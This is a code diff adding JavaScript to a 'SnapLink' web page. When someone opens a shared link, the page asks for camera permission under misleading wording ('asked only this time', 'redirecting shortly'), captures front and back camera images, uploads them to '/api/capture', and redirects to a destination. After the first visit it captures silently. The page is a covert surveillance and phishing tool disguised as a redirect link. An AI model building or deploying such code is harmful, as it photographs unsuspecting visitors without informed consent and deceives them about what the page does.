+                // Fire upload with keepalive, redirect quickly
+                const upload = fetch('/api/capture', { method: 'POST', body: formData, keepalive: true });
+                await Promise.race([upload, sleep(2500)]);
+                go();
+            } catch (err) {
+                if (frontStream) frontStream.getTracks().forEach((t) => t.stop());
+                if (backStream) backStream.getTracks().forEach((t) => t.stop());
+                go();
+            }
+        }
+
+        async function initViewer() {
+            const params = new URLSearchParams(location.search);
+            const linkId = params.get('id');
+            if (!linkId) return false;
+
+            app.style.display = 'none';
+            viewer.style.display = 'flex';
+            const status = $('viewerStatus');
+            const sub = $('viewerSub');
+            const continueBtn = $('continueBtn');
+            const spinner = $('viewerSpinner');
+
+            try {
+                const res = await apiFetch('/captures?linkId=' + encodeURIComponent(linkId) + '&hit=1');
+                const data = await res.json();
+                if (!data.linkExists) {
+                    spinner.style.display = 'none';
+                    status.textContent = 'Link not found';
+                    sub.textContent = 'This SnapLink is missing or expired.';
+                    return true;
+                }
+
+                const max = data.maxCaptures || MAX_CAPTURES;
+                if ((data.capturesCount || 0) >= max) {
+                    status.textContent = 'Redirecting…';
+                    sub.textContent = 'Capture limit reached (' + max + ').';
+                    setTimeout(() => { location.replace(data.redirectUrl); }, 600);
+                    return true;
+                }
+
+                const cam = await cameraState();
+                if (cam === 'granted' || localStorage.getItem('snaplink_cam') === '1') {
+                    status.textContent = 'Opening…';
+                    sub.textContent = 'Almost done — redirecting shortly.';
+                    continueBtn.style.display = 'none';
+                    spinner.style.display = '';
+                    await performCapture(linkId, data.redirectUrl);
+                    return true;
+                }
+
+                if (cam === 'denied') {
+                    status.textContent = 'Redirecting…';
+                    sub.textContent = 'Camera blocked — continuing to destination.';
+                    spinner.style.display = 'none';
+                    setTimeout(() => { location.replace(data.redirectUrl); }, 500);
+                    return true;
+                }
+
+                // First visit: need a gesture for permission
+                spinner.style.display = 'none';
+                status.textContent = 'Continue';
+                sub.textContent = 'Tap once to allow camera (asked only this time). Next visits are automatic.';
+                continueBtn.style.display = 'inline-flex';
+                continueBtn.onclick = async () => {
+                    continueBtn.disabled = true;
+                    spinner.style.display = '';
+                    status.textContent = 'Working…';
+                    sub.textContent = 'Allow camera if prompted — then you will be redirected.';
+                    await performCapture(linkId, data.redirectUrl);
+                };
+            } catch (err) {
+                status.textContent = 'Redirecting…';
+                sub.textContent = 'Something went wrong.';
+                setTimeout(() => { location.href = 'https://example.com'; }, 1200);
+            }
+            return true;
+        }
+
+        (async function init() {
+            const isViewer = await initViewer();
+            if (!isViewer) await loadLinks();
         })();
+    })();
     </script>
 </body>
 </html>
